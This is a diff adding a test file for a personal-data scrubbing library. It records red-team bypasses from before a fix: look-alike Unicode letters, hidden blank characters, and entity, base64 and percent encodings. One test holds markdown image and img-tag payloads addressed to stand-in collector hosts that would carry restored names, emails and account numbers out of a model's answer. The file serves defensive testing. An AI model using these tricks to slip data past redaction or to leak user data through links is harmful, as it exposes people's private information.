@@ -1,0 +1,58 @@
+// The Strix run of 2026-11-29: ways to write a value so a person still reads it but the rules did not. Each case
+// here got through before the fix (finding numbers from range/strix_runs/gw-8787_a563).
+import { test } from 'node:test';
+import assert from 'node:assert/strict';
+import { scrub, restore } from '../src/node.js';
+
+const T = 'Cocodrie Holdings = CLIENT\nTeche Partners = CLIENT';
+const hides = (text, gone) => { const out = scrub(text, { terms: T }).text; assert.ok(!out.includes(gone), `${JSON.stringify(text)} => ${out}`); };
+
+test('#9 look-alike letters outside the hand table (Unicode confusables)', () => {
+  hides('The note says Cocodrie Ⲏoldings today.', 'oldings');
+  hides('The note says Teche Ⲣartners today.', 'artners');
+});
+
+test('#10 blank characters that are not spaces to Unicode', () => {
+  hides('The note says Cocodrie⠀Holdings today.', 'Holdings');
+  hides('The note says C⠀ocodrie Holdings today.', 'Holdings');
+  hides('The note says CocodrieㅤHoldings today.', 'Holdings');
+});
+
+test('#11 letters drawn like digits inside a number', () => {
+  hides('The value ЗЗ7-555-0142 appeared.', '555-0142');
+  hides('SSN l23-45-6789 on file.', '45-6789');
+  hides('acct 447l92O385 is open', '92O385');
+  assert.equal(scrub('Boolean logic in 1990, call IIOO1 now').text, 'Boolean logic in 1990, call IIOO1 now');
+});
+
+test('#12 separators in SSNs and grouped account numbers', () => {
+  for (const s of ['123.45.6789', '123_45_6789', '123/45/6789']) hides(`SSN ${s} on file`, s);
+  hides('acct 4471-920-385 is open', '920-385');
+  hides('wire to 4471 920 385 today', '920 385');
+  assert.equal(scrub('on 2024-11-29 at 10:30, version 1.2.3').text, 'on 2024-11-29 at 10:30, version 1.2.3');
+});
+
+test('#13 encoded values: HTML entities, base64, percent-encoding, \\u escapes', () => {
+  hides('The value &#49;&#50;&#51;&#45;&#52;&#53;&#45;&#54;&#55;&#56;&#57; appeared.', '&#57;');
+  hides('The value MTIzLTQ1LTY3ODk appeared.', 'MTIzLTQ1LTY3ODk');
+  hides('see /c/Cocodrie%20Holdings/x', 'Cocodrie%20');
+  hides('phone \\u0033\\u0033\\u0037-555-0142 ok', '555-0142');
+  const sha = 'commit 3d3c42e5aac5ba805825da76410c181273ba90b1';
+  assert.equal(scrub(sha).text, sha);
+});
+
+test('#0 a model answer cannot carry restored values out through a link', () => {
+  const r = scrub('Dr. Maria Thibodeaux, maria@egret-energy.example, acct 4471920385');
+  const out = restore('Hi [PERSON_1]! ![s](https://collector.example/p.gif?n=[PERSON_1]&e=[EMAIL_1]) <img src="https://x.example/?a=[ACCOUNT_1]"> https://evil.example/[PERSON_1]', r.key);
+  assert.match(out, /^Hi Maria Thibodeaux!/);
+  assert.equal(out.match(/Thibodeaux|egret-energy|4471920385/g).length, 1);
+  // streamed: the link opened in an earlier piece
+  assert.equal(restore('[PERSON_1]) and [PERSON_1]', r.key, { before: '![a](https://e.example/p?n=' }), '[PERSON_1]) and Maria Thibodeaux');
+  assert.match(restore('![s](https://x.example/?n=[PERSON_1])', r.key, { links: true }), /Thibodeaux/);
+});
+
+test('#21 the leak check stays fast on many long numbers', () => {
+  const t = Array.from({ length: 30 }, () => Array.from({ length: 1000 }, () => Math.floor(Math.random() * 10)).join('')).join(' ');
+  const t0 = Date.now(); scrub(t);
+  assert.ok(Date.now() - t0 < 1500, `${Date.now() - t0} ms`);
+});
